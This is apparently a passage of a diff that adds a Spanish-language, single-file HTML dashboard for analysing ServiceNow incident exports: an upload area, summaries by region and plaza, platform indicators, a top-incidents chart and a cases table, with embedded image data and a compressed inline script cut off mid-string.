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" alt="Cajas inteligentes Glory" width="303" height="456"><figcaption>Cajas inteligentes Glory</figcaption></figure>
+
+    <div id="drop" tabindex="0" role="button" aria-label="Seleccionar archivo de ServiceNow">
+      <svg class="ants" aria-hidden="true"><rect x="1" y="1" rx="18" ry="18"/></svg>
+      
+      <div class="ghost" aria-hidden="true">
+        <span class="gx">X</span><span class="gn">incident - 2026-11-04….xlsx</span>
+      </div>
+      <div class="drop-ic">
+        <span class="ring"></span><span class="ring r2"></span>
+        <svg viewBox="0 0 24 24" width="36" height="36" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+          <path d="M14 3H7a2 2 0 0 0-2 2v14a2 2 0 0 0 2 2h10a2 2 0 0 0 2-2V8z"/><path d="M14 3v5h5"/><g class="arr"><path d="M12 17v-6"/><path d="m9.5 13.5 2.5-2.5 2.5 2.5"/></g>
+        </svg>
+      </div>
+      <b id="dropTitle">Arrastra y suelta tu reporte aquí</b>
+      <span class="drop-sub">o</span>
+      <span class="btn pri drop-btn">Seleccionar archivo</span>
+      <span class="drop-hint"><span class="fmt">.xlsx</span><span class="fmt">.csv</span> incident - AAAA-MM-DD….xlsx</span>
+    </div>
+
+    <ol class="steps2">
+      <li><span class="st-n">1</span><span class="st-ic"><svg viewBox="0 0 24 24" aria-hidden="true"><path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/><path d="m7 10 5 5 5-5"/><path d="M12 15V3"/></svg></span>
+        <div><b>Exporta</b><span>Incidentes de ServiceNow a Excel</span></div></li>
+      <li class="st-arrow" aria-hidden="true"><svg viewBox="0 0 24 24"><path d="m9 18 6-6-6-6"/></svg></li>
+      <li><span class="st-n">2</span><span class="st-ic"><svg viewBox="0 0 24 24" aria-hidden="true"><path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/><path d="m17 8-5-5-5 5"/><path d="M12 3v12"/></svg></span>
+        <div><b>Carga</b><span>Suelta el archivo en el recuadro</span></div></li>
+      <li class="st-arrow" aria-hidden="true"><svg viewBox="0 0 24 24"><path d="m9 18 6-6-6-6"/></svg></li>
+      <li><span class="st-n">3</span><span class="st-ic"><svg viewBox="0 0 24 24" aria-hidden="true"><path d="M3 3v18h18"/><path d="M18 17V9"/><path d="M13 17V5"/><path d="M8 17v-3"/></svg></span>
+        <div><b>Revisa</b><span>Folios, plataformas y rezago</span></div></li>
+    </ol>
+    <p class="privacy"><svg viewBox="0 0 24 24" aria-hidden="true"><rect width="18" height="11" x="3" y="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>El archivo se procesa solo en tu equipo; no se envía a ningún servidor.</p>
+    <div class="err" id="err"></div>
+    
+    <p class="credit" id="credit" data-cr></p>
+  </section>
+  <input type="file" id="file" accept=".xlsx,.csv" class="hidden">
+
+  
+  <section id="skel" class="skel hidden" aria-hidden="true">
+    <div class="sk-card sk-sum"><div class="sk sk-total"></div><div class="sk-lines"><div class="sk w60"></div><div class="sk w40"></div></div></div>
+    <div class="sk-card"><div class="sk w30 h18"></div><div class="sk w100 h28"></div><div class="sk w100"></div><div class="sk w100"></div><div class="sk w100"></div><div class="sk w80"></div></div>
+    <div class="sk-card"><div class="sk w25 h18"></div><div class="sk-row"><div class="sk sk-ring"></div><div class="sk-lines"><div class="sk w70"></div><div class="sk w50"></div><div class="sk w60"></div></div></div></div>
+  </section>
+
+  <div id="app" class="hidden">
+    
+    <section class="pcover" id="pcover" aria-hidden="true"></section>
+    <div class="info hidden">
+      <span class="lbl">Archivo</span><b id="fName"></b>
+      <span class="sepv"></span>
+      <span class="lbl">Fecha del reporte</span><input type="date" id="corte" title="Se toma del nombre del archivo. Puedes cambiarla.">
+      <span class="sepv"></span>
+      <span>Días de rezago = fecha del reporte − fecha de apertura del folio</span>
+    </div>
+
+
+    <section class="card sumcard" id="secSum" data-name="resumen-region">
+      <div class="sum-row">
+        <div class="sum-total" data-name="total-ci-sin-resolver" data-shot-root>
+          <span class="st-bg" aria-hidden="true"><i class="orb"></i></span>
+          
+          <div class="shot noprint st-shot"><button class="btn sm" data-act="copy" title="Copiar imagen del total" aria-label="Copiar imagen del total"><i data-ic="copy"></i></button><button class="btn sm" data-act="png" title="Descargar imagen del total" aria-label="Descargar imagen del total"><i data-ic="download"></i></button></div>
+          <div class="st-txt">
+            <span class="st-lbl">CI sin resolver</span>
+            <span class="st-date" id="sumDate"><i data-ic="calendar" data-s="13"></i><span>al —</span></span>
+            <b id="sumNum">0</b>
+            <span class="st-sub" id="sumSub">folios activos</span>
+          </div>
+          <div class="st-ring" title="Porcentaje de folios en rojo (7+ días)">
+            <svg viewBox="0 0 64 64" aria-hidden="true"><circle class="rg-bg" cx="32" cy="32" r="27"/><circle class="rg-fg" id="sumRing" cx="32" cy="32" r="27"/></svg>
+            <span><b id="sumPct">0%</b><small>en rojo</small></span>
+          </div>
+        </div>
+        <div class="sum-side">
+          <div class="sum-head">
+            <div class="sum-tt"><span class="hic"><i data-ic="pin"></i></span>
+              <div><b>Plazas involucradas</b><small id="sumLg"></small></div></div>
+            <div class="sum-filters">
+              <select id="selRegion" aria-label="Región" title="Región"></select>
+              <select id="selPlaza" aria-label="Plaza" title="Plaza"></select>
+              <button type="button" class="ibtn" id="sumReset" title="Mostrar todas las plazas" aria-label="Mostrar todas las plazas"><i data-ic="refresh" data-s="15"></i></button>
+              <div class="shot noprint"><button class="btn sm" data-act="copy" title="Copiar imagen" aria-label="Copiar imagen"><i data-ic="copy"></i></button><button class="btn sm" data-act="png" title="Descargar imagen" aria-label="Descargar imagen"><i data-ic="download"></i></button></div>
+            </div>
+          </div>
+          <div class="sum-pz" id="sumPz"></div>
+        </div>
+      </div>
+    </section>
+
+
+    <div class="grid">
+      <section class="card" id="secPlazas" data-name="folios-por-plaza-y-asignado">
+        <div class="card-h">
+          <div><h2><span class="hic"><i data-ic="users"></i></span>Folios por plaza, asignado y plataforma</h2>
+          <p>Seleccione una plaza o una persona para ver el detalle de sus folios.</p>
+          <div class="shot noprint"><button class="btn sm" data-act="copy"><i data-ic="copy"></i>Copiar imagen</button><button class="btn sm" data-act="png"><i data-ic="download"></i>Descargar imagen</button></div></div>
+          <div class="seg noprint" id="seg"></div>
+        </div>
+        <div class="tw piv-w"><table class="xl" id="piv"></table></div>
+      </section>
+
+      <section class="card" data-name="distribucion-por-plaza">
+        <div class="card-h"><div><h2><span class="hic"><i data-ic="pie"></i></span>Distribución por plaza</h2>
+        <p>Seleccione una plaza para filtrar el detalle.</p>
+        <div class="shot noprint"><button class="btn sm" data-act="copy"><i data-ic="copy"></i>Copiar imagen</button><button class="btn sm" data-act="png"><i data-ic="download"></i>Descargar imagen</button></div></div></div>
+        <div class="donut" id="dist"></div>
+      </section>
+    </div>
+
+    <section class="card" id="secPlat" data-name="indicadores-por-plataforma">
+      <div class="card-h"><div><h2><span class="hic"><i data-ic="activity"></i></span>Indicadores por plataforma</h2>
+      <p>Rezago y cumplimiento de cada plataforma. Seleccione una fila para filtrar el reporte.</p>
+      <div class="shot noprint"><button class="btn sm" data-act="copy"><i data-ic="copy"></i>Copiar imagen</button><button class="btn sm" data-act="png"><i data-ic="download"></i>Descargar imagen</button></div></div></div>
+      <div class="tw"><table class="pt" id="kpiPlat"></table></div>
+    </section>
+
+    <section class="card" id="secTop" data-name="top-incidencias">
+      <div class="card-h"><div><h2><span class="hic"><i data-ic="bars"></i></span>Top de incidencias</h2>
+      <p id="topSub">Tipos de falla más frecuentes. Seleccione una barra para ver esos folios.</p>
+      <div class="shot noprint"><button class="btn sm" data-act="copy"><i data-ic="copy"></i>Copiar imagen</button><button class="btn sm" data-act="png"><i data-ic="download"></i>Descargar imagen</button></div></div></div>
+      <div class="bars" id="top"></div>
+    </section>
+
+
+    <section class="card" id="casesCard" data-name="casos-activos">
+      <div class="card-h">
+        <div><h2><span class="hic"><i data-ic="list"></i></span>Casos activos <span class="count" id="cnt"></span></h2>
+        <p>Ordenados del más atrasado al más reciente. Seleccione un encabezado para cambiar el orden.</p>
+        <div class="shot noprint"><button class="btn sm" data-act="copy"><i data-ic="copy"></i>Copiar imagen</button><button class="btn sm" data-act="png"><i data-ic="download"></i>Descargar imagen</button></div></div>
+        <div class="tools noprint">
+          <div class="seg dens" id="density" role="group" aria-label="Densidad de la tabla" title="Compacta muestra más filas en pantalla">
+            <button data-d="comoda">Cómoda</button><button data-d="compacta">Compacta</button>
+          </div>
+          <span id="chips"></span>
+          <input type="search" id="q" placeholder="Buscar folio, tienda o persona">
+        </div>
+      </div>
+      <div class="tw"><table class="cases" id="cases"></table></div>
+    </section>
+
+    <div class="actions noprint" id="barBtns">
+      <button class="btn" id="bNew" title="Cargar otro archivo"><i data-ic="upload"></i><span class="albl">Cargar otro archivo</span></button>
+      <button class="btn" id="bExp" title="Exportar a Excel"><i data-ic="sheet"></i><span class="albl">Exportar a Excel</span></button>
+      <button class="btn pri" id="bPrint" title="Imprimir / PDF"><i data-ic="printer"></i><span class="albl">Imprimir / PDF</span></button>
+    </div>
+    <footer class="rfoot" id="rfoot"></footer>
+
+  </div>
+</main>
+
+<script>(()=>{const z="H4sIAAAAAAACCqy8SZPjSJYmeI9fgfLKSjMvuFGxQxEeHiUgQRIkSBAEQBBkSnYlVgIg9p2IDJH+K33sQ8sc5jD3qevMfxoBzdzdzDyyakRmnGKgUpenT9/yvaeqEP/p8fEj8uVX5LefHprKQ6q6DJ364fNP4F+RL+M/5D/+l5OlWYU8bhondL1PSBw6XuqEFrLSZh+RMHXKpqotN6uQ3CotxG9SJ8xSq0SqMEXCtPbK1KtfiP0r+MnJ0qpGVrOdrCFfkN9+QpAq8Lz6Z+Thl9yqA8T98mGL0wghMhaBEAg2fp4IhGjxVxUIgRABTryueCIM9vwB/PqKCoUQLfVuEPWmC0RwMiDej/qhDiI4+wfdnusePv2EIE3lldXbNTAIgbdPhEUh1MsqqCdKZF7/Rqj2TtUJSyf2EKf/8oH7gDi3Lx/YD0j55cNbZgniB4rkEzmB7FvGGISc4OS3TjiCIeyEpb9ymofeGz4JfELgCE5PIMfjGII/j8ERiBATSL5nACe+dbp3vCsGG74St613UiARssVhgMO3PI4CNbi3deRYR/8g9/aJ/Eo9Dqu3dgIRJsDJ90OIP6iD7+tIhAkmGP6uDif+qBK+VN6ZcLL8NjJRek6NdKFbB18+4NQHJPDCS1A/l/svH+AH5HZ/lv2XD8QHpLyNX68JUwjOOE/4BB/t+2nCPY0mTDnYWDX+Gk06wDHn3gMhkAk3GvBXNtysS+PMct/pEsHpVyaPj1RE+vXvJ6J9emNWCTuqkx4/T2+ljxMIThvfpN/k///Mh7MIfKLHD/LDfGSLf1thXt7B482EDMIZo+O3b22eQXAoUu+nfcXHsyyZ1xUI0dJvGQ+e7gp6o1jiu2LhXa/MXa849ZVLr/8BusiAaZm3K8OQEYxwhPzBDciW+c/FZ8B3y/imECfwnOtbfRAIjk8waOCE9cqXn+gJRz5xE/ytIjgExxESITcEgXxbj2PFXupa5Q8mDl+Z+LMoyLsoqK8m/g6EiPY91L6vIREce0aGF8dK69J69vBXgDiqYETE8bv88gHHfrBRaDEI8wJI2BNOtDgxfDcir/LStyoiEDIg3pIZVdPi+H+hCfKd3xA4crdi5Bu4xp7/Zq4EpxEcPjFPDMI8MV97laMY33TjEByOPZ5e9erf2hVExlW+BdLkXjWi8jfSnl96VfAOg3HC4hDuxYa4Jw7hJiz9/HiuYyYshRATltoQOAJ/FA0dvMOG0fNfER1Jvif6NBJ9uhMlEZx5j8iMSLbf5OaH8VdXz+LbJUuRPAvTuvrygSAQEhn/RnsmJhRzL3Av/jRG4Xvl2O07UL2RLT1KiH1iERZhf7AdzvjGg+3F8Tuw+W5Z43IRzMEQFiERbvwTyYp8IhDy6V0YwyYkQuAWPuEo5P54NkxyQiHY16ms2CvfGgCBT9gx0jzBJ/xVyvJETiiIYPETRHCK/57JjIsP3iRE4/gn8v36uHcuNy6ZfR3NLKcO27C+/QAjRPBExU8kwm04hLwXROJ7lE+vaVZ77zGCwF5hBHHHCOKOEcwrjPjHrk28x/R7ML6jJPGaZ7sMPd+xKu+HfAszXstuBMsn6ocs8j3Gv+Ga+mOun+dtwtgN08s7IyGIV7M+QzR8F2hweP5hbeJ7zt6nt8T7WMEFxDu63B8GsNdhhwmoe/TBXr6pl28YfEP8wLPc6l0CTiI4HpDvZiP/qzhPnxMMwV5QYcwhcYhgY9WPkRZ/P5Z8H+XOP+AN035PffExeX4GpWfgtfI6y99aMYbgjMG+NYgfdhVcgjMIJlL3LwSfEGPeS9MWfk+cx4kmHIJPKFokJwzxpvpprN5Qz